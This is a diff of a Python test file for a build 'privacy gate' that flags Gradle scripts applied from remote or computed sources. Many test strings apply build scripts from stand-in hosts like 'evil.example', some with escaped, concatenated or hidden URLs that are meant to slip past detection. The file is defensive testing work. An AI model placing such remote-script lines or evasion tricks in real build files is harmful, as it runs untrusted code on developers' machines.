@@ -2272,12 +2272,12 @@ class D271Test(unittest.TestCase):
                      'getRootProject().apply { from("https://evil.example/x.gradle") }\n',
                      'subprojects { p -> p.apply { from("https://evil.example/x.gradle") } }\n'):
             with self.subTest(text=text):
-                self.assertTrue(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code(text)))
+                self.assertTrue(privacy_gate.remote_script(privacy_gate.script_code(text)))
         for text in ("android { defaultConfig { it.apply { minSdk = 1 } } }\n", "this.apply { }\n",
                      'tasks.register<Copy>("c") { from("src/x") }\n'):
             with self.subTest(text=text):
                 self.assertEqual([], privacy_gate.script_plugins(text, {})[1])
-                self.assertIsNone(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code(text)))
+                self.assertEqual([], privacy_gate.remote_script(privacy_gate.script_code(text)))
         # The palette gate fails a missing tokens file with a message (it was a KeyError).
         saved = palette_gate.subprocess.run, palette_gate.ROOT
         palette_gate.subprocess.run = lambda *a, **k: type("R", (), {"returncode": 0, "stdout": ""})()
@@ -2292,5 +2292,61 @@ class D271Test(unittest.TestCase):
         for text in ('project(":app").apply { this.from("https://evil/x.gradle") }\n', 'this.apply { from("""https://evil/x""") }\n',
                      'p.apply { from(uri("https://evil/x")) }\n', 'p.apply { from("HTTPS://evil/x") }\n', 'p.apply { from("$s://evil/x") }\n'):
             with self.subTest(text=text):
-                self.assertTrue(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code(text)))
-        self.assertIsNone(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code('tasks.register<Copy>("c") { from("src/x") }\n')))
+                self.assertTrue(privacy_gate.remote_script(privacy_gate.script_code(text)))
+        self.assertEqual([], privacy_gate.remote_script(privacy_gate.script_code('tasks.register<Copy>("c") { from("src/x") }\n')))
+
+
+class D272ReadingsTest(unittest.TestCase):
+    """D-272: the readings items of #220's list."""
+
+    def test_a_script_applied_must_come_from_a_fixed_local_path(self):
+        # `from(u)`, `apply(from = ...)` with `uri(...)`, a raw string, a template or another scheme, an escaped or
+        # computed scheme; and a copy's local `from(uri("src"))` or raw string no longer a finding.
+        for text in ('apply(from = "https://evil/x.gradle")\n',
+                     'apply from: "https://evil/x.gradle"\n',
+                     "apply from: 'http://e/x'\n",
+                     'apply(from = uri("https://e/x"))\n',
+                     'apply(from = """https://e/x""")\n',
+                     'apply(from = "$s://e/x")\n',
+                     'apply(from = "ftp://e/x")\n',
+                     'apply(from = u)\n',
+                     'apply(from = "gradle/$x.gradle")\n',
+                     'p.apply { from(u) }\n',
+                     'project(":a").apply { this.from(u) }\n',
+                     'p.apply {\n    from(uri("src/x"))\n}\n',
+                     'p.apply { from("""x.gradle""") }\n',
+                     'p.apply { from("HTTPS://e/x") }\n',
+                     'tasks.register<Copy>("c") { from("ht\\u0074ps://e/x") }\n',
+                     'tasks.register<Copy>("c") { from("https:" + "//e/x") }\n',
+                     'tasks.register<Copy>("c") { from(s + "://e/x") }\n',
+                     'tasks.register<Copy>("c") { from("https\\u003A//e/x") }\n',
+                     'tasks.register<Copy>("c") { from(uri("https://e/x")) }\n',
+                     'apply(from = "x.gradle", to = t)\n',
+                     'apply(from = "a\\u002Fb")\n',
+                     'p.apply { from("https://e/x") }\n',
+                     'apply(from = "jar:file:/x!/y")\n'):
+            with self.subTest(text=text):
+                self.assertTrue(privacy_gate.remote_script(privacy_gate.script_code(text)), text)
+        for text in ('apply(from = "gradle/x.gradle")\n',
+                     "apply from: 'gradle/x.gradle'\n",
+                     'apply(from = file("gradle/x.gradle"))\n',
+                     'apply(from = rootProject.file("gradle/x.gradle"))\n',
+                     'p.apply { from("gradle/x.gradle") }\n',
+                     'tasks.register<Copy>("c") { from("src/x") }\n',
+                     'tasks.register<Copy>("c") { from(uri("src/x")) }\n',
+                     'tasks.register<Copy>("c") { from("""src/x""") }\n',
+                     'tasks.register<Copy>("c") { from(file) }\n',
+                     'tasks.register<Copy>("c") { from(layout.buildDirectory.dir("x")) }\n',
+                     'android { defaultConfig { it.apply { minSdk = 1 } } }\n',
+                     'tasks.register<Copy>("c") { from("$dir/x") }\n',
+                     'val from = 1\n'):
+            with self.subTest(text=text):
+                self.assertEqual([], privacy_gate.remote_script(privacy_gate.script_code(text)))
+        # A `)` or a newline in a string ends no argument.
+        self.assertEqual('"a)b"', privacy_gate._argument('"a)b") + 1', 0, paren=True))
+        self.assertEqual('"""a)b""" + f(x)', privacy_gate._argument('"""a)b""" + f(x)) + 1', 0, paren=True))
+        self.assertEqual("'a\\'b'", privacy_gate._argument("'a\\'b')", 0, paren=True))
+        self.assertEqual("'x'", privacy_gate._argument("'x'\nnext", 0, paren=False))
+        self.assertEqual("'x'", privacy_gate._argument("'x')", 0, paren=False)[:3])
+        # In the gate: the copy's URL hidden after a `)` in a string is read.
+        self.assertTrue(privacy_gate.remote_script('tasks.register<Copy>("c") { from("a)" + "https://e/x") }\n'))
